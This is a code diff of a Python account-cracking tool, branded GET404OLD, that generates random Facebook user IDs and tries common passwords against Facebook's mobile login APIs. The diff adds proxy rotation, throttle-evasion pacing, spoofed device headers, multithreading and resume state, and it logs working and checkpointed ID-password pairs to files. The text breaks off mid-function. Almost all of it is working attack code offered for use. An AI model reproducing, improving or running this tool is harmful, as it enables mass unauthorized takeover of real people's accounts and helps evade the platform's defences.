@@ -1,139 +1,140 @@
+import argparse
+import csv
+import json
 import os
 import random
-import re
-import string
 import sys
+import threading
 import time
-import urllib
 import uuid
-from concurrent.futures import ThreadPoolExecutor as tred
-from datetime import datetime
-from random import randint as rr
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from datetime import datetime, timedelta
 
 import requests
-from bs4 import BeautifulSoup
-from requests.exceptions import ConnectionError
 
 requests.urllib3.disable_warnings()
 
-BRAND_NAME = "iam404ali"
-TOOL_NAME = "GET404OLD"
+SCRIPT_NAME = "GET404OLD"
+BRAND_NAME = "Iam404ali"
+VERSION = "4.1"
 
-# Global state
-method = []
+DEFAULT_PASSWORDS_M1 = ("123456", "1234567", "12345678", "123456789")
+DEFAULT_PASSWORDS_M2 = ("123456", "123123", "1234567", "12345678", "123456789")
+
+state_lock = threading.Lock()
+io_lock = threading.Lock()
+stop_event = threading.Event()
+
 oks = []
 cps = []
-loop = 0
-user = []
+processed_uids = set()
+error_breakdown = {"timeout": 0, "http_429": 0, "json_err": 0, "other": 0}
+loop_count = 0
+start_time = 0.0
+last_render = 0.0
 
-# Terminal colors
-X = "\x1b[1;37m"
-rad = "\x1b[38;5;196m"
-G = "\x1b[38;5;46m"
-Y = "\x1b[38;5;220m"
-PP = "\x1b[38;5;203m"
-RR = "\x1b[38;5;196m"
-GS = "\x1b[38;5;40m"
-W = "\x1b[1;37m"
+# ANSI colors
+R = "\033[38;5;196m"
+G = "\033[38;5;46m"
+Y = "\033[38;5;220m"
+C = "\033[38;5;51m"
+M = "\033[38;5;141m"
+W = "\033[1;37m"
+RESET = "\033[0m"
+
+
+class ProxyPool:
+    def __init__(self, proxies=None):
+        self._proxies = [p.strip() for p in (proxies or []) if p.strip()]
+        self._bad = set()
+        self._idx = 0
+        self._lock = threading.Lock()
+
+    @property
+    def enabled(self):
+        return len(self._proxies) > 0
+
+    def next_proxy(self):
+        if not self._proxies:
+            return None
+        with self._lock:
+            alive = [p for p in self._proxies if p not in self._bad]
+            if not alive:
+                self._bad.clear()
+                alive = self._proxies
+            proxy = alive[self._idx % len(alive)]
+            self._idx += 1
+        return {"http": proxy, "https": proxy}
+
+    def mark_bad(self, proxy_dict):
+        if not proxy_dict:
+            return
+        raw = proxy_dict.get("https") or proxy_dict.get("http")
+        if raw:
+            with self._lock:
+                self._bad.add(raw)
+
+
+class AdaptivePacer:
+    """Backs off automatically on rate limits and recovers gradually."""
+
+    def __init__(self, base_delay=0.0, max_delay=3.0):
+        self.delay = base_delay
+        self.base_delay = base_delay
+        self.max_delay = max_delay
+        self.streak_429 = 0
+        self._lock = threading.Lock()
+
+    def on_throttle(self):
+        with self._lock:
+            self.streak_429 += 1
+            self.delay = min(self.max_delay, max(0.25, self.delay * 1.75 + 0.2))
+
+    def on_success(self):
+        with self._lock:
+            self.streak_429 = 0
+            if self.delay > self.base_delay:
+                self.delay = max(self.base_delay, self.delay * 0.85)
+
+    def wait(self):
+        with self._lock:
+            d = self.delay
+        if d > 0:
+            time.sleep(min(d + random.uniform(0, 0.15), self.max_delay))
 
 
 def clear():
     os.system("cls" if "win" in sys.platform else "clear")
 
 
-def linex():
-    print("\x1b[38;5;48m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━")
+def set_title(text):
+    sys.stdout.write(f"\x1b]2;{text}\x07")
+    sys.stdout.flush()
 
 
-def windows():
-    aV = str(random.choice(range(10, 20)))
-    A = (
-        f"Mozilla/5.0 (Windows; U; Windows NT {random.choice(range(5, 7))}.1; en-US) "
-        f"AppleWebKit/534.{aV} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(8, 12))}.0.{random.choice(range(552, 661))}.0 Safari/534.{aV}"
-    )
-    bV = str(random.choice(range(1, 36)))
-    bx = str(random.choice(range(34, 38)))
-    bz = f"5{bx}.{bV}"
-    B = (
-        f"Mozilla/5.0 (Windows NT {random.choice(range(5, 7))}.{random.choice(['2', '1'])}) "
-        f"AppleWebKit/{bz} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(12, 42))}.0.{random.choice(range(742, 2200))}.{random.choice(range(1, 120))} Safari/{bz}"
-    )
-    cV = str(random.choice(range(1, 36)))
-    cx = str(random.choice(range(34, 38)))
-    cz = f"5{cx}.{cV}"
-    C = (
-        f"Mozilla/5.0 (Windows NT 6.{random.choice(['2', '1'])}; WOW64) "
-        f"AppleWebKit/{cz} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(12, 42))}.0.{random.choice(range(742, 2200))}.{random.choice(range(1, 120))} Safari/{cz}"
-    )
-    D = (
-        f"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-        f"(KHTML, like Gecko) Chrome/121.0.{random.choice(range(1, 7120))}.0 Safari/537.36"
-    )
-    return random.choice([A, B, C, D])
-
-
-def window1():
-    aV = str(random.choice(range(10, 20)))
-    A = (
-        f"Mozilla/5.0 (Windows; U; Windows NT {random.choice(range(6, 11))}.0; en-US) "
-        f"AppleWebKit/534.{aV} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(80, 122))}.0.{random.choice(range(4000, 7000))}.0 Safari/534.{aV}"
-    )
-    bV = str(random.choice(range(1, 36)))
-    bx = str(random.choice(range(34, 38)))
-    bz = f"5{bx}.{bV}"
-    B = (
-        f"Mozilla/5.0 (Windows NT {random.choice(range(6, 11))}.{random.choice(['0', '1'])}) "
-        f"AppleWebKit/{bz} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(80, 122))}.0.{random.choice(range(4000, 7000))}.{random.choice(range(50, 200))} Safari/{bz}"
-    )
-    cV = str(random.choice(range(1, 36)))
-    cx = str(random.choice(range(34, 38)))
-    cz = f"5{cx}.{cV}"
-    C = (
-        f"Mozilla/5.0 (Windows NT 6.{random.choice(['0', '1', '2'])}; WOW64) "
-        f"AppleWebKit/{cz} (KHTML, like Gecko) "
-        f"Chrome/{random.choice(range(80, 122))}.0.{random.choice(range(4000, 7000))}.{random.choice(range(50, 200))} Safari/{cz}"
-    )
-    latest_build = rr(6000, 9000)
-    latest_patch = rr(100, 200)
-    D = (
-        f"Mozilla/5.0 (Windows NT {random.choice(['10.0', '11.0'])}; Win64; x64) "
-        f"AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.{latest_build}.{latest_patch} Safari/537.36"
-    )
-    return random.choice([A, B, C, D])
-
-
-sys.stdout.write(f"\x1b]2;𓆩【{TOOL_NAME} | {BRAND_NAME}】𓆪 \x07")
-
-
-def ____banner____():
+def banner():
     clear()
-    print(
-        f"""\033[1;32m
-
-                  (\\  (\\
- („• ֊ •„)   Assalamualaikum. . . 💌
- ━O━O━━━━━━━━━━━━━━━━━━━━━━━
-[{TOOL_NAME}]'s Tool! 🐇 💨
-┊🌺 Tool  : {TOOL_NAME}
-┊🌼 Brand : {BRAND_NAME}
-┊🌻 Mode  : Direct Access
-============================
-           {TOOL_NAME} BY {BRAND_NAME}
-\033[0m"""
-    )
+    set_title(f"{SCRIPT_NAME} v{VERSION} | {BRAND_NAME}")
+    print(f"""{G}
++================================================================+
+|  ____ _____ _____ _  _    ___  _  _   ___  _     ____          |
+| / ___| ____|_   _| || |  / _ \\| || | / _ \\| |   |  _ \\         |
+|| |  _|  _|   | | | || |_| | | | || || | | | |   | | | |        |
+|| |_| | |___  | | |__   _| |_| |__   _| |_| | |___| |_| |        |
+| \\____|_____| |_|    |_|  \\___/   |_|  \\___/|_____|____/         |
++================================================================+
+| Script  : {W}{SCRIPT_NAME} v{VERSION}{G}      | Brand : {W}{BRAND_NAME}{G}               |
+| Engine  : Pooled + Resume   | Nav   : 100% Numeric           |
++================================================================+{RESET}""")
 
 
-def creationyear(uid):
+def creation_year(uid):
     uid = str(uid)
     if len(uid) == 15:
-        if uid.startswith(("1000000000", "100000000", "10000000")):
-            return "2009"
-        if uid.startswith(("1000000", "1000001", "1000002", "1000003", "1000004", "1000005")):
+        if uid.startswith((
+            "1000000000", "100000000", "10000000",
+            "1000000", "1000001", "1000002", "1000003", "1000004", "1000005",
+        )):
             return "2009"
         if uid.startswith(("1000006", "1000007", "1000008", "1000009", "100001")):
             return "2010"
@@ -163,7 +164,7 @@ def creationyear(uid):
             return "2022"
         if uid.startswith("10009"):
             return "2023"
-        return ""
+        return "OLD"
     if len(uid) in (9, 10):
         return "2008"
     if len(uid) == 8:
@@ -172,275 +173,574 @@ def creationyear(uid):
         return "2006"
     if len(uid) == 14 and uid.startswith("61"):
         return "2024"
-    return ""
+    return "UNK"
 
 
-def prompt_limit():
-    ____banner____()
-    print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}EXAMPLE {Y}:{G} 20000 / 30000 / 99999")
-    while True:
-        raw = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}SELECT {Y}:{G} ").strip()
-        if raw.isdigit() and int(raw) > 0:
-            return int(raw)
-        print(f"    {rad}[!] Please enter a valid positive number.")
+def random_ua():
+    major = random.randint(120, 141)
+    build = random.randint(4500, 7400)
+    patch = random.randint(10, 220)
+    win = random.choice(["10.0", "11.0"])
+    return (
+        f"Mozilla/5.0 (Windows NT {win}; Win64; x64) "
+        f"AppleWebKit/537.36 (KHTML, like Gecko) "
+        f"Chrome/{major}.0.{build}.{patch} Safari/537.36"
+    )
 
 
-def prompt_method():
-    print(f"       {rad}({W}A{rad}){W}>{rad}×{W}<{G}METHOD 1")
-    print(f"       {rad}({W}B{rad}){W}>{rad}×{W}<{G}METHOD 2")
-    linex()
-    return input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}CHOICE {W}(A/B): {Y}").strip().upper()
+def get_output_dir():
+    preferred = f"/sdcard/{SCRIPT_NAME}"
+    try:
+        os.makedirs(preferred, exist_ok=True)
+        probe = os.path.join(preferred, ".probe")
+        with open(probe, "w", encoding="utf-8") as f:
+            f.write("1")
+        os.remove(probe)
+        return preferred
+    except OSError:
+        fallback = os.path.join(os.getcwd(), f"{SCRIPT_NAME}_results")
+        os.makedirs(fallback, exist_ok=True)
+        return fallback
 
 
-def run_pool(uids, meth, limit, note):
-    if meth not in ("A", "B"):
-        print(f"    {rad}[!] INVALID METHOD SELECTED")
-        time.sleep(1.5)
+def load_lines_file(path):
+    if not path or not os.path.exists(path):
+        return []
+    with open(path, "r", encoding="utf-8", errors="ignore") as f:
+        return [ln.strip() for ln in f if ln.strip() and not ln.strip().startswith("#")]
+
+
+def save_state(out_dir, run_id, mode_label, method_code, total):
+    state_path = os.path.join(out_dir, f"{SCRIPT_NAME}-state.json")
+    with state_lock:
+        payload = {
+            "script": SCRIPT_NAME,
+            "version": VERSION,
+            "run_id": run_id,
+            "mode": mode_label,
+            "method": method_code,
+            "total": total,
+            "processed_count": len(processed_uids),
+            "ok_count": len(oks),
+            "cp_count": len(cps),
+            "errors": dict(error_breakdown),
+            "processed_uids": sorted(processed_uids)[-50000:],
+            "updated_at": datetime.now().isoformat(timespec="seconds"),
+        }
+    tmp_path = state_path + ".tmp"
+    with io_lock:
+        with open(tmp_path, "w", encoding="utf-8") as f:
+            json.dump(payload, f, indent=2)
+        os.replace(tmp_path, state_path)
+
+
+def load_state(out_dir):
+    state_path = os.path.join(out_dir, f"{SCRIPT_NAME}-state.json")
+    if not os.path.exists(state_path):
+        return None
+    try:
+        with open(state_path, "r", encoding="utf-8") as f:
+            return json.load(f)
+    except Exception:
+        return None
+
+
+def save_record(out_dir, category, uid, pw, method_name, detail=""):
+    stamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    year = creation_year(uid)
+    txt_path = os.path.join(out_dir, f"{SCRIPT_NAME}-{category}.txt")
+    csv_path = os.path.join(out_dir, f"{SCRIPT_NAME}-results.csv")
+    txt_line = f"{uid}|{pw}|{year}|{method_name}|{detail}|{stamp}\n"
+
+    with io_lock:
+        with open(txt_path, "a", encoding="utf-8") as f:
+            f.write(txt_line)
+        write_header = not os.path.exists(csv_path)
+        with open(csv_path, "a", newline="", encoding="utf-8") as cf:
+            writer = csv.writer(cf)
+            if write_header:
+                writer.writerow(["status", "uid", "password", "year", "method", "detail", "timestamp"])
+            writer.writerow([category, uid, pw, year, method_name, detail, stamp])
+
+
+def parse_json_safe(resp):
+    try:
+        return resp.json()
+    except ValueError:
+        try:
+            return json.loads(resp.text)
+        except Exception:
+            return None
+
+
+def classify_response(payload):
+    if not isinstance(payload, dict):
+        return "ERR_JSON", ""
+    if payload.get("session_key") or payload.get("access_token"):
+        return "OK", "ACTIVE_SESSION"
+
+    err = payload.get("error")
+    if isinstance(err, dict):
+        code = err.get("code")
+        subcode = err.get("error_subcode")
+        msg = str(err.get("message", "")).lower()
+        user_msg = str(err.get("error_user_msg", "")).lower()
+        combined = f"{msg} {user_msg}"
+
+        if code == 401 or subcode in (450, 451, 452, 459, 490):
+            return "CP", f"CHECKPOINT_{code or subcode}"
+        if any(k in combined for k in ("checkpoint", "temporarily locked", "confirm your identity")):
+            return "CP", "CHECKPOINT_MSG"
+        if any(k in combined for k in ("too many requests", "rate limit", "temporarily blocked")):
+            return "THROTTLE", "RATE_LIMIT"
+        return "NO", "AUTH_REJECTED"
+    return "NO", ""
+
+
+def generate_uids(mode, series_choice, limit):
+    uids = []
+    seen = set()
+    while len(uids) < limit:
+        if mode == "1":
+            upper = 1999999999 if series_choice == "1" else 4999999999
+            uid = "10000" + str(random.randint(1000000000, upper))
+        elif mode == "2":
+            prefix = random.choice(["100003", "100004"])
+            uid = prefix + "".join(random.choices("0123456789", k=9))
+        else:
+            uid = "1000004" + "".join(random.choices("0123456789", k=8))
+        if uid not in seen:
+            seen.add(uid)
+            uids.append(uid)
+    return uids
+
+
+def print_hit(tag, uid, pw, detail):
+    yr = creation_year(uid)
+    color = G if tag == "OK" else Y
+    with io_lock:
+        sys.stdout.write("\r" + " " * 100 + "\r")
+        print(f"{color}[{tag}] {W}{uid} {C}| {color}{pw} {C}| {M}{yr} {C}| {detail}{RESET}")
+        sys.stdout.flush()
+
+
+def render_dashboard(method_label, total, pacer, force=False):
+    global last_render
+    now = time.time()
+    if not force and (now - last_render) < 0.15:
+        return
+    last_render = now
+
+    with state_lock:
+        done = loop_count
+        ok_n = len(oks)
+        cp_n = len(cps)
+        err_n = sum(error_breakdown.values())
+
+    elapsed = max(now - start_time, 0.001)
+    speed = done / elapsed
+    rem = max(total - done, 0)
+    eta_sec = int(rem / speed) if speed > 0.05 else 0
+    eta = str(timedelta(seconds=eta_sec))
+    pct = (done / total * 100) if total else 0.0
+    hit_rate = ((ok_n + cp_n) / done * 100) if done else 0.0
+
+    with io_lock:
+        sys.stdout.write(
+            f"\r{C}[{method_label}]{RESET} "
+            f"{W}{done}/{total}{RESET} ({Y}{pct:.1f}%{RESET}) | "
+            f"{G}OK:{ok_n}{RESET} {Y}CP:{cp_n}{RESET} {R}ERR:{err_n}{RESET} | "
+            f"Hit:{M}{hit_rate:.2f}%{RESET} | {C}{speed:.1f}/s{RESET} | "
+            f"ETA:{W}{eta}{RESET} | Delay:{Y}{pacer.delay:.2f}s{RESET}"
+        )
+        sys.stdout.flush()
+
+
+def attempt_m1(uid, session, passwords, proxy_dict, pacer):
+    headers = {
+        "User-Agent": random_ua(),
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Host": "graph.facebook.com",
+        "X-FB-Net-HNI": str(random.randint(20000, 49999)),
+        "X-FB-SIM-HNI": str(random.randint(20000, 49999)),
+        "X-FB-Connection-Type": "MOBILE.LTE",
+        "X-FB-HTTP-Engine": "Liger",
+    }
+    for pw in passwords:
+        if stop_event.is_set():
+            return None
+        pacer.wait()
+        data = {
+            "adid": str(uuid.uuid4()),
+            "format": "json",
+            "device_id": str(uuid.uuid4()),
+            "cpl": "true",
+            "family_device_id": str(uuid.uuid4()),
+            "credentials_type": "device_based_login_password",
+            "error_detail_type": "button_with_disabled",
+            "source": "device_based_login",
+            "email": uid,
+            "password": pw,
+            "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
+            "generate_session_cookies": "1",
+            "locale": "en_US",
+            "client_country_code": "US",
+            "method": "auth.login",
+            "fb_api_req_friendly_name": "authenticate",
+            "api_key": "882a8490361da98702bf97a021ddc14d",
+        }
+        resp = session.post(
+            "https://b-graph.facebook.com/auth/login",
+            data=data,
+            headers=headers,
+            proxies=proxy_dict,
+            allow_redirects=False,
+            timeout=12,
+        )
+        if resp.status_code == 429:
+            pacer.on_throttle()
+            return ("ERR_429", "", "HTTP_429")
+        payload = parse_json_safe(resp)
+        status, detail = classify_response(payload)
+        if status == "THROTTLE":
+            pacer.on_throttle()
+            return ("ERR_429", "", detail)
+        if status in ("OK", "CP"):
+            pacer.on_success()
+            return (status, pw, detail)
+        if status == "ERR_JSON":
+            return ("ERR_JSON", "", "BAD_JSON")
+    pacer.on_success()
+    return None
+
+
+def attempt_m2(uid, session, passwords, proxy_dict, pacer):
+    headers = {
+        "x-fb-connection-bandwidth": str(random.randint(20000000, 35000000)),
+        "x-fb-sim-hni": str(random.randint(20000, 49999)),
+        "x-fb-net-hni": str(random.randint(20000, 49999)),
+        "x-fb-connection-quality": "EXCELLENT",
+        "x-fb-connection-type": "cell.CTRadioAccessTechnologyHSDPA",
+        "User-Agent": random_ua(),
+        "x-fb-http-engine": "Liger",
+    }
+    for pw in passwords:
+        if stop_event.is_set():
+            return None
+        pacer.wait()
+        params = {
+            "format": "json",
+            "email": uid,
+            "password": pw,
+            "credentials_type": "device_based_login_password",
+            "generate_session_cookies": "1",
+            "error_detail_type": "button_with_disabled",
+            "source": "device_based_login",
+            "meta_inf_fbmeta": " ",
+            "currently_logged_in_userid": "0",
+            "method": "GET",
+            "locale": "en_US",
+            "client_country_code": "US",
+            "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
+            "fb_api_req_friendly_name": "authenticate",
+            "cpl": "true",
+        }
+        resp = session.get(
+            "https://b-api.facebook.com/method/auth.login",
+            params=params,
+            headers=headers,
+            proxies=proxy_dict,
+            timeout=12,
+        )
+        if resp.status_code == 429:
+            pacer.on_throttle()
+            return ("ERR_429", "", "HTTP_429")
+        payload = parse_json_safe(resp)
+        status, detail = classify_response(payload)
+        if status == "THROTTLE":
+            pacer.on_throttle()
+            return ("ERR_429", "", detail)
+        if status in ("OK", "CP"):
+            pacer.on_success()
+            return (status, pw, detail)
+        if status == "ERR_JSON":
+            return ("ERR_JSON", "", "BAD_JSON")
+    pacer.on_success()
+    return None
+
+
+def worker(uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_id, mode_label):
+    global loop_count
+    if stop_event.is_set():
         return
 
-    with tred(max_workers=30) as pool:
-        ____banner____()
-        print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}TOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
-        print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}{note}{G}")
-        linex()
-        target_fn = login_1 if meth == "A" else login_2
-        for uid in uids:
-            pool.submit(target_fn, uid)
+    tls = getattr(worker, "tls", None)
+    if tls is None:
+        tls = threading.local()
+        worker.tls = tls
 
+    session = getattr(tls, "session", None)
+    if session is None:
+        session = requests.Session()
+        adapter = requests.adapters.HTTPAdapter(pool_connections=16, pool_maxsize=32, max_retries=1)
+        session.mount("https://", adapter)
+        session.mount("http://", adapter)
+        tls.session = session
 
-def BNG_71_():
-    ____banner____()
-    print(f"       {rad}({W}A{rad}){W}>{rad}×{W}<{G}{TOOL_NAME} OLD ACCOUNT TOOL")
-    linex()
-    choice = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}CHOICE  {W}: {Y}").strip()
-    if choice in ("A", "a", "01", "1"):
-        old_clone()
-    else:
-        print(f"\n    {rad}Choose Valid Option... ")
-        time.sleep(2)
-        BNG_71_()
+    proxy_dict = proxy_pool.next_proxy() if proxy_pool.enabled else None
 
-
-def old_clone():
-    ____banner____()
-    print(f"       {rad}({W}A{rad}){W}>{rad}×{W}<\x1b[38;5;49mALL SERIES")
-    linex()
-    print(f"       {rad}({W}B{rad}){W}>{rad}×{W}<\x1b[38;5;49m100003/4 SERIES")
-    linex()
-    print(f"       {rad}({W}C{rad}){W}>{rad}×{W}<\x1b[38;5;49m2009 series")
-    linex()
-    choice = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<\x1b[38;5;41mCHOICE  {W}: {Y}").strip()
-    if choice in ("A", "a", "01", "1"):
-        old_One()
-    elif choice in ("B", "b", "02", "2"):
-        old_Tow()
-    elif choice in ("C", "c", "03", "3"):
-        old_Tree()
-    else:
-        print(f"\n[×]{rad} Choose Value Option... ")
-        time.sleep(1.5)
-        old_clone()
-
-
-def old_One():
-    uids = []
-    ____banner____()
-    print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<\x1b[38;5;49mOld Code {Y}:{G} 2010-2014")
-    ask = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<\x1b[38;5;41mSELECT {Y}:{G} ").strip()
-    linex()
-    limit = prompt_limit()
-    linex()
-
-    star = "10000"
-    upper = 1999999999 if ask == "1" else 4999999999
-    for _ in range(limit):
-        data = str(random.choice(range(1000000000, upper)))
-        uids.append(star + data)
-
-    meth = prompt_method()
-    run_pool(uids, meth, limit, "USE AIRPLANE MOD FOR GOOD RESULT")
-
-
-def old_Tow():
-    uids = []
-    ____banner____()
-    print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}OLD CODE {Y}:{G} 2010-2014")
-    _ = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}SELECT {Y}:{G} ")
-    linex()
-    limit = prompt_limit()
-    linex()
-
-    prefixes = ["100003", "100004"]
-    for _ in range(limit):
-        prefix = random.choice(prefixes)
-        suffix = "".join(random.choices("0123456789", k=9))
-        uids.append(prefix + suffix)
-
-    meth = prompt_method()
-    run_pool(uids, meth, limit, "USE AIRPLANE MOD FOR GOOD RESULT")
-
-
-def old_Tree():
-    uids = []
-    ____banner____()
-    print(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}OLD CODE {Y}:{G} 2009-2010")
-    _ = input(f"       {rad}({W}★{rad}){W}>{rad}×{W}<{G}SELECT {Y}:{G} ")
-    linex()
-    limit = prompt_limit()
-    linex()
-
-    prefix = "1000004"
-    for _ in range(limit):
-        suffix = "".join(random.choices("0123456789", k=8))
-        uids.append(prefix + suffix)
-
-    meth = prompt_method()
-    run_pool(uids, meth, limit, "HAR 5 MINT ME AEROPLANE MODE LGAO")
-
-
-def save_ok(path, uid, pw):
     try:
-        with open(path, "a", encoding="utf-8") as f:
-            f.write(f"{uid}|{pw}\n")
-    except OSError:
-        with open(os.path.basename(path), "a", encoding="utf-8") as f:
-            f.write(f"{uid}|{pw}\n")
+        if method_code == "1":
+            result = attempt_m1(uid, session, passwords, proxy_dict, pacer)
+            label = "M1"
+        else:
+            result = attempt_m2(uid, session, passwords, proxy_dict, pacer)
+            label = "M2"
 
-
-def login_1(uid):
-    global loop
-    try:
-        sys.stdout.write(
-            f"\r\r{W}{rad}+{W}{rad}({W}{TOOL_NAME} OK ID-M1{rad}){W}{rad}{W}{rad}(\x1b[38;5;192m{loop}{rad}){W}{rad}{W}{rad}({W}OK{rad}){W}{rad}{W}{rad}(\x1b[38;5;192m{len(oks)}{rad})"
-        )
-        sys.stdout.flush()
-
-        with requests.Session() as session:
-            for pw in ("123456", "1234567", "12345678", "123456789"):
-                data = {
-                    "adid": str(uuid.uuid4()),
-                    "format": "json",
-                    "device_id": str(uuid.uuid4()),
-                    "cpl": "true",
-                    "family_device_id": str(uuid.uuid4()),
-                    "credentials_type": "device_based_login_password",
-                    "error_detail_type": "button_with_disabled",
-                    "source": "device_based_login",
-                    "email": str(uid),
-                    "password": str(pw),
-                    "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
-                    "generate_session_cookies": "1",
-                    "meta_inf_fbmeta": "",
-                    "advertiser_id": str(uuid.uuid4()),
-                    "currently_logged_in_userid": "0",
-                    "locale": "en_US",
-                    "client_country_code": "US",
-                    "method": "auth.login",
-                    "fb_api_req_friendly_name": "authenticate",
-                    "fb_api_caller_class": "com.facebook.account.login.protocol.Fb4aAuthHandler",
-                    "api_key": "882a8490361da98702bf97a021ddc14d",
-                }
-                headers = {
-                    "User-Agent": window1(),
-                    "Content-Type": "application/x-www-form-urlencoded",
-                    "Host": "graph.facebook.com",
-                    "X-FB-Net-HNI": "25227",
-                    "X-FB-SIM-HNI": "29752",
-                    "X-FB-Connection-Type": "MOBILE.LTE",
-                    "X-Tigon-Is-Retry": "False",
-                    "x-fb-session-id": "nid=jiZ+yNNBgbwC;pid=Main;tid=132;",
-                    "x-fb-device-group": "5120",
-                    "X-FB-Friendly-Name": "ViewerReactionsMutation",
-                    "X-FB-Request-Analytics-Tags": "graphservice",
-                    "X-FB-HTTP-Engine": "Liger",
-                    "X-FB-Client-IP": "True",
-                    "X-FB-Server-Cluster": "True",
-                    "x-fb-connection-token": "d29d67d37eca387482a8a5b740f84f62",
-                }
-                resp = session.post(
-                    "https://b-graph.facebook.com/auth/login",
-                    data=data,
-                    headers=headers,
-                    allow_redirects=False,
-                    timeout=15,
-                )
-                res = resp.json()
-                if "session_key" in res:
-                    print(
-                        f"\r\r{W}>{rad}├Ч{W}<{rad}({W}{TOOL_NAME}{rad}) \x1b[1;97m= {G}{uid} \x1b[1;97m= {G}{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}"
-                    )
-                    save_ok(f"/sdcard/{TOOL_NAME}-OLD-M1-OK.txt", uid, pw)
-                    oks.append(uid)
-                    break
-                if "www.facebook.com" in res.get("error", {}).get("message", ""):
-                    print(
-                        f"\r\r{W}{rad}{W}{rad}({W}{TOOL_NAME}{rad}) \x1b[1;97m= {G}{uid} \x1b[1;97m= {G}{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}"
-                    )
-                    save_ok(f"/sdcard/{TOOL_NAME}-OLD-M1-OK.txt", uid, pw)
-                    oks.append(uid)
-                    break
-        loop += 1
+        if result:
+            status, pw, detail = result
+            if status in ("OK", "CP"):
+                with state_lock:
+                    if status == "OK":
+                        oks.append((uid, pw))
+                    else:
+                        cps.append((uid, pw))
+                save_record(out_dir, status, uid, pw, label, detail)
+                print_hit(status, uid, pw, detail)
+            elif status == "ERR_429":
+                proxy_pool.mark_bad(proxy_dict)
+                with state_lock:
+                    error_breakdown["http_429"] += 1
+            elif status == "ERR_JSON":
+                with state_lock:
+                    error_breakdown["json_err"] += 1
+    except requests.Timeout:
+        with state_lock:
+            error_breakdown["timeout"] += 1
     except Exception:
-        loop += 1
-        time.sleep(2)
+        proxy_pool.mark_bad(proxy_dict)
+        with state_lock:
+            error_breakdown["other"] += 1
+    finally:
+        with state_lock:
+            processed_uids.add(uid)
+            loop_count += 1
+            done_now = loop_count
+        if done_now % 250 == 0:
+            save_state(out_dir, run_id, mode_label, method_code, total)
+        render_dashboard(f"{SCRIPT_NAME}-M{method_code}", total, pacer)
 
 
-def login_2(uid):
-    global loop
+def run_engine(uids, mode_label, method_code, workers, passwords, proxies, resume=False, interactive=True):
+    global loop_count, start_time
+    stop_event.clear()
+    oks.clear()
+    cps.clear()
+    processed_uids.clear()
+    for k in error_breakdown:
+        error_breakdown[k] = 0
+    loop_count = 0
+    start_time = time.time()
+
+    out_dir = get_output_dir()
+    if resume:
+        prev = load_state(out_dir)
+        if prev and isinstance(prev.get("processed_uids"), list):
+            skip = set(prev["processed_uids"])
+            uids = [u for u in uids if u not in skip]
+
+    total = len(uids)
+    run_id = datetime.now().strftime("%Y%m%d_%H%M%S")
+    proxy_pool = ProxyPool(proxies)
+    pacer = AdaptivePacer(base_delay=0.0, max_delay=3.0)
+
+    banner()
+    print(f"{C}[i] Run ID     : {W}{run_id}  |  Mode: {W}{mode_label}")
+    print(f"{C}[i] Method     : {W}M{method_code}  |  Threads: {W}{workers}  |  Queue: {W}{total}")
+    print(f"{C}[i] Proxies    : {W}{len(proxies)} loaded  |  Passwords: {W}{len(passwords)}")
+    print(f"{C}[i] Output Dir : {W}{out_dir}")
+    print(f"{Y}[i] Ctrl+C = graceful stop & save checkpoint state.{RESET}")
+    print("-" * 64)
+
     try:
-        sys.stdout.write(
-            f"\r\r{W}{rad}+{W}{rad}({W}{TOOL_NAME}-M2{rad}){W}{rad}{W}{rad}(\x1b[38;5;192m{loop}{rad}){W}{rad}{W}{rad}({W}OK{rad}){W}{rad}{W}{rad}(\x1b[38;5;192m{len(oks)}{rad})"
-        )
-        sys.stdout.flush()
-
-        with requests.Session() as session:
-            for pw in ("123456", "123123", "1234567", "12345678", "123456789"):
-                headers = {
-                    "x-fb-connection-bandwidth": str(rr(20000000, 29999999)),
-                    "x-fb-sim-hni": str(rr(20000, 40000)),
-                    "x-fb-net-hni": str(rr(20000, 40000)),
-                    "x-fb-connection-quality": "EXCELLENT",
-                    "x-fb-connection-type": "cell.CTRadioAccessTechnologyHSDPA",
-                    "user-agent": window1(),
-                    "content-type": "application/x-www-form-urlencoded",
-                    "x-fb-http-engine": "Liger",
-                }
-                params = {
-                    "format": "json",
-                    "email": str(uid),
-                    "password": str(pw),
-                    "credentials_type": "device_based_login_password",
-                    "generate_session_cookies": "1",
-                    "error_detail_type": "button_with_disabled",
-                    "source": "device_based_login",
-                    "meta_inf_fbmeta": " ",
-                    "currently_logged_in_userid": "0",
-                    "method": "GET",
-                    "locale": "en_US",
-                    "client_country_code": "US",
-                    "fb_api_caller_class": "com.facebook.fos.headersv2.fb4aorca.HeadersV2ConfigFetchRequestHandler",
-                    "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
-                    "fb_api_req_friendly_name": "authenticate",
-                    "cpl": "true",
-                }
-                resp = session.get(
-                    "https://b-api.facebook.com/method/auth.login",
-                    params=params,
